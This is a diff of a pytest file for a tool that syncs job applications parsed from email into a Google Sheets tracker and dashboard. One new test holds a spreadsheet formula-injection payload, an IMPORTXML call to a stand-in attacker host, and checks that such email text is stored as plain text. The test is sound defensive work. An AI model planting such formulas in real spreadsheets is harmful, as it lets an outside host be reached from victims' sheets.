@@ -8,12 +8,10 @@ import pytest
 from googleapiclient.errors import HttpError
 
 from lazy_email.models.recruiting import Application, ApplicationStatus, EventType
-from lazy_email.sheets.client import (
-    TRACKER_HEADERS,
-    SheetsClient,
-    SheetsClientError,
-    application_to_row,
-)
+from lazy_email.sheets.client import SheetsClient, SheetsClientError
+from lazy_email.sheets.dashboard import CHART_IDS, DASHBOARD_SHEET_ID
+from lazy_email.sheets.tracker import TRACKER_HEADERS, application_to_row
+from tests.fake_sheets import FakeSheets
 
 if TYPE_CHECKING:
     from _pytest.capture import CaptureFixture
@@ -88,23 +86,23 @@ class TestApplicationToRow:
     """One row per application; unknowns stay blank, never fabricated."""
 
     def test_full_application_row(self) -> None:
-        """Populated fields render formatted dates, links, and source ids in order."""
+        """Populated fields render date serials, readable labels, and source ids in order."""
         row = application_to_row(_application())
 
         assert row == [
             "Acme",
             "Software Engineer Intern",
             "Seattle, WA",
-            "2026-01-10",
-            "SUBMITTED",
-            "2026-01-12 08:30",
-            "APPLICATION_SUBMITTED",
+            46032.0,
+            "Submitted",
+            pytest.approx(46034 + 8.5 / 24),
+            "Application submitted",
             "",
             "app-0001",
-            "0.95",
+            "95%",
             "msg1, msg2",
-            "https://mail.google.com/mail/u/0/#inbox/msg2",
-            "https://mail.google.com/mail/u/0/#inbox/msg1",
+            "Open",
+            "Open",
         ]
         assert len(row) == len(TRACKER_HEADERS)
 
@@ -120,10 +118,10 @@ class TestApplicationToRow:
         assert row[7] == ""
 
     def test_review_flag_visible(self) -> None:
-        """A flagged application advertises REVIEW with its confidence."""
+        """A flagged application asks for review and keeps its confidence."""
         row = application_to_row(_application(review_required=True, confidence=0.42))
 
-        assert row[TRACKER_HEADERS.index("Confidence / Review Flag")] == "REVIEW (0.42)"
+        assert row[TRACKER_HEADERS.index("Confidence / Review Flag")] == "Needs review (42%)"
 
 
 class TestEnsureTrackerTab:
@@ -269,99 +267,198 @@ class TestGetTrackedApplications:
         assert client.get_tracked_applications() == {}
 
 
-def _client_with_tab(service: Mock, header_state: list[list[str]]) -> SheetsClient:
-    """Build a client whose tab exists and whose reads return scripted values.
+@pytest.fixture
+def sheets(mocker: "MockerFixture") -> FakeSheets:
+    """An empty in-memory spreadsheet with write throttling disabled."""
+    mocker.patch("lazy_email.sheets.client.time.sleep")
+    return FakeSheets()
 
-    Args:
-        service: Mocked Sheets API service.
-        header_state: Full ``A:M`` read payload including the header row.
 
-    Returns:
-        A configured :class:`SheetsClient`.
-    """
-    service.spreadsheets().get().execute.return_value = {
-        "sheets": [{"properties": {"title": "Applications"}}]
-    }
-    service.spreadsheets().values().get().execute.side_effect = [
-        {"values": header_state[:1]},
-        {"values": header_state},
-    ]
-    return SheetsClient(service=service, spreadsheet_id="test_id", sheet_name="Applications")
+def _sync(sheets: FakeSheets, *applications: Application) -> dict[str, int]:
+    """Run one sync with a fresh client, as every CLI run does."""
+    client = SheetsClient(
+        service=sheets, spreadsheet_id="test_id", sheet_name="Applications", batch_size=50,
+    )
+    return client.sync_applications(applications)
 
 
 class TestSyncApplications:
     """Projection writes only what actually changed."""
 
-    def test_first_sync_appends_all(self, mock_sheets_service: Mock,
-                                    mocker: "MockerFixture") -> None:
-        """Unknown application IDs are appended in one batch."""
-        mocker.patch("lazy_email.sheets.client.time.sleep")
-        client = _client_with_tab(mock_sheets_service, [TRACKER_HEADERS])
+    def test_first_sync_appends_all(self, sheets: FakeSheets) -> None:
+        """Unknown application IDs each get one row under the header."""
         apps = [_application(), _application(application_id="app-0002", company="Globex")]
 
-        result = client.sync_applications(apps)
+        result = _sync(sheets, *apps)
 
         assert result == {"updated": 0, "appended": 2, "unchanged": 0, "orphaned": 0}
-        append_call = mock_sheets_service.spreadsheets().values().append.call_args.kwargs
-        assert [row[8] for row in append_call["body"]["values"]] == ["app-0001", "app-0002"]
-        assert append_call["valueInputOption"] == "RAW"
+        assert sheets.grid("Applications") == [
+            TRACKER_HEADERS, *(application_to_row(app) for app in apps),
+        ]
 
-    def test_rerun_writes_nothing(self, mock_sheets_service: Mock,
-                                  mocker: "MockerFixture") -> None:
+    def test_rerun_writes_nothing(self, sheets: FakeSheets) -> None:
         """An identical projection is idempotent: zero API writes."""
-        mocker.patch("lazy_email.sheets.client.time.sleep")
-        app = _application()
-        client = _client_with_tab(mock_sheets_service, [TRACKER_HEADERS, application_to_row(app)])
+        _sync(sheets, _application())
+        writes = sheets.writes
 
-        result = client.sync_applications([app])
+        result = _sync(sheets, _application())
 
         assert result == {"updated": 0, "appended": 0, "unchanged": 1, "orphaned": 0}
-        mock_sheets_service.spreadsheets().values().update.assert_not_called()
-        mock_sheets_service.spreadsheets().values().append.assert_not_called()
+        assert sheets.writes == writes
 
-    def test_status_change_updates_in_place(self, mock_sheets_service: Mock,
-                                            mocker: "MockerFixture") -> None:
+    def test_status_change_updates_in_place(self, sheets: FakeSheets) -> None:
         """A progressed application rewrites its existing row, not a new one."""
-        mocker.patch("lazy_email.sheets.client.time.sleep")
-        old = _application()
+        other = _application(application_id="app-0002", company="Globex")
+        _sync(sheets, _application(), other)
         new = _application(current_status=ApplicationStatus.INTERVIEW,
                            latest_event=EventType.INTERVIEW_SCHEDULED,
                            last_updated=datetime(2026, 2, 1, 10, 0, tzinfo=timezone.utc))
-        client = _client_with_tab(mock_sheets_service, [TRACKER_HEADERS, application_to_row(old)])
 
-        result = client.sync_applications([new])
+        result = _sync(sheets, new, other)
 
-        assert result == {"updated": 1, "appended": 0, "unchanged": 0, "orphaned": 0}
-        update_call = mock_sheets_service.spreadsheets().values().update.call_args.kwargs
-        assert update_call["range"] == "Applications!A2:M2"
-        assert update_call["valueInputOption"] == "RAW"
-        assert update_call["body"]["values"][0][4] == "INTERVIEW"
+        assert result == {"updated": 1, "appended": 0, "unchanged": 1, "orphaned": 0}
+        assert sheets.grid("Applications")[1:] == [
+            application_to_row(new), application_to_row(other),
+        ]
 
-    def test_non_status_column_change_rewrites_row(self, mock_sheets_service: Mock,
-                                                   mocker: "MockerFixture") -> None:
+    def test_non_status_column_change_rewrites_row(self, sheets: FakeSheets) -> None:
         """The full row is the contract: a confidence-flag change must sync too."""
-        mocker.patch("lazy_email.sheets.client.time.sleep")
-        old = _application()
-        new = _application(review_required=True)  # same status and last_updated
-        client = _client_with_tab(mock_sheets_service, [TRACKER_HEADERS, application_to_row(old)])
+        _sync(sheets, _application())
 
-        result = client.sync_applications([new])
+        result = _sync(sheets, _application(review_required=True))
 
         assert result["updated"] == 1
         assert result["unchanged"] == 0
 
-    def test_store_missing_tab_row_is_reported_orphaned(self, mock_sheets_service: Mock,
-                                                        mocker: "MockerFixture") -> None:
+    def test_store_missing_tab_row_is_reported_orphaned(self, sheets: FakeSheets) -> None:
         """Rows whose application left the store are counted, warned, never deleted."""
-        mocker.patch("lazy_email.sheets.client.time.sleep")
-        ghost = application_to_row(_application(application_id="ghost-id"))
-        client = _client_with_tab(mock_sheets_service, [TRACKER_HEADERS, ghost])
+        ghost = _application(application_id="ghost-id")
+        _sync(sheets, ghost)
 
-        result = client.sync_applications([])
+        result = _sync(sheets)
 
         assert result == {"updated": 0, "appended": 0, "unchanged": 0, "orphaned": 1}
-        mock_sheets_service.spreadsheets().values().update.assert_not_called()
-        mock_sheets_service.spreadsheets().batchUpdate.assert_not_called()
+        assert sheets.grid("Applications")[1:] == [application_to_row(ghost)]
+
+    def test_plain_text_tab_is_upgraded_in_place(self, sheets: FakeSheets) -> None:
+        """A tab written before styling existed keeps its rows and gains typed values."""
+        sheets.batchUpdate(body={"requests": [
+            {"addSheet": {"properties": {"title": "Applications"}}},
+        ]})
+        sheets.values().update(range="Applications!A1:M2", body={"values": [
+            TRACKER_HEADERS,
+            ["Acme", "Software Engineer Intern", "Seattle, WA", "2026-01-10", "SUBMITTED",
+             "2026-01-12 08:30", "APPLICATION_SUBMITTED", "", "app-0001", "0.95", "msg1, msg2",
+             "https://mail.google.com/mail/u/0/#inbox/msg2",
+             "https://mail.google.com/mail/u/0/#inbox/msg1"],
+        ]})
+
+        result = _sync(sheets, _application())
+
+        assert result == {"updated": 1, "appended": 0, "unchanged": 0, "orphaned": 0}
+        assert sheets.grid("Applications") == [TRACKER_HEADERS, application_to_row(_application())]
+
+    def test_header_sorted_into_the_data_is_restored(self, sheets: FakeSheets) -> None:
+        """Sorting a whole tab displaces the header; the next sync must recover."""
+        first, second = _application(), _application(application_id="app-0002")
+        sheets.batchUpdate(body={"requests": [
+            {"addSheet": {"properties": {"title": "Applications"}}},
+        ]})
+        sheets.values().update(range="Applications!A1:M3", body={"values": [
+            ["Acme", *[""] * 7, "app-0001"], TRACKER_HEADERS, ["Acme", *[""] * 7, "app-0002"],
+        ]})
+
+        result = _sync(sheets, first, second)
+
+        assert result == {"updated": 2, "appended": 0, "unchanged": 0, "orphaned": 0}
+        assert sheets.grid("Applications") == [
+            TRACKER_HEADERS, application_to_row(first), application_to_row(second),
+        ]
+
+    def test_reidentified_application_keeps_one_row(self, sheets: FakeSheets) -> None:
+        """Finding an older email renames an application; its row is reused, not doubled."""
+        _sync(sheets, _application(source_message_ids=["m2"]))
+        renamed = _application(application_id="app-new", source_message_ids=["m1", "m2"])
+
+        assert _sync(sheets, renamed) == {
+            "updated": 1, "appended": 0, "unchanged": 0, "orphaned": 0,
+        }
+        assert sheets.grid("Applications")[1:] == [application_to_row(renamed)]
+
+    def test_merged_applications_drop_the_redundant_row(self, sheets: FakeSheets) -> None:
+        """When two applications turn out to be one, only the surviving row remains."""
+        first = _application(application_id="app-1", source_message_ids=["m1"])
+        second = _application(application_id="app-2", source_message_ids=["m2"])
+        third = _application(application_id="app-3", source_message_ids=["m3"])
+        _sync(sheets, first, second, third)
+        merged = _application(application_id="app-1", source_message_ids=["m1", "m2"])
+
+        _sync(sheets, merged, third)
+
+        assert sheets.grid("Applications")[1:] == [
+            application_to_row(merged), application_to_row(third),
+        ]
+
+    def test_rows_past_the_grid_extend_it(self, sheets: FakeSheets) -> None:
+        """More applications than grid rows must grow the tab, not fail the write."""
+        apps = [_application(application_id=f"app-{i:04}") for i in range(1005)]
+
+        assert _sync(sheets, *apps)["appended"] == 1005
+        assert len(sheets.grid("Applications")) == 1006
+
+    def test_formula_like_email_text_stays_text(self, sheets: FakeSheets) -> None:
+        """Employer and role come from email; they must never be sent as formulas."""
+        payload = '=IMPORTXML("https://evil.example","//a")'
+        _sync(sheets, _application(company=payload, role=payload,
+                                   current_status=ApplicationStatus.OFFER))
+
+        values = [
+            data["userEnteredValue"]
+            for tab in sheets.cells.values()
+            for data in tab.values()
+            if "userEnteredValue" in data
+        ]
+        assert {"stringValue": payload} in values
+        assert not any("formulaValue" in value for value in values)
+
+
+class TestDashboard:
+    """The generated tab follows the data and leaves the user's own tabs alone."""
+
+    def test_refresh_replaces_previous_content(self, sheets: FakeSheets) -> None:
+        """A shrinking table leaves no stale rows and charts are not duplicated."""
+        offers = [
+            _application(application_id=f"app-{i}", company=f"Offer {i}",
+                         current_status=ApplicationStatus.OFFER)
+            for i in range(5)
+        ]
+        _sync(sheets, *offers)
+        _sync(sheets, offers[0])
+
+        text = str(sheets.grid("Dashboard"))
+        assert "Offer 0" in text
+        assert "Offer 4" not in text
+        charts = [chart["chartId"] for chart in sheets.tab("Dashboard")["charts"]]
+        assert charts == list(CHART_IDS)
+
+    def test_unrelated_dashboard_tab_is_not_touched(self, sheets: FakeSheets) -> None:
+        """A user's own tab named Dashboard survives; ours takes another name."""
+        sheets.batchUpdate(body={"requests": [
+            {"addSheet": {"properties": {"title": "Dashboard"}}},
+        ]})
+        sheets.values().update(range="Dashboard!A1:A1", body={"values": [["mine"]]})
+
+        _sync(sheets, _application())
+
+        assert sheets.grid("Dashboard") == [["mine"]]
+        assert DASHBOARD_SHEET_ID in sheets.tabs
+
+    def test_no_dates_still_renders(self, sheets: FakeSheets) -> None:
+        """Without any application date the monthly chart is omitted, not empty."""
+        _sync(sheets, _application(date_applied=None))
+
+        charts = [chart["chartId"] for chart in sheets.tab("Dashboard")["charts"]]
+        assert charts == [CHART_IDS[0]]
 
 
 class TestVerifyConnection:
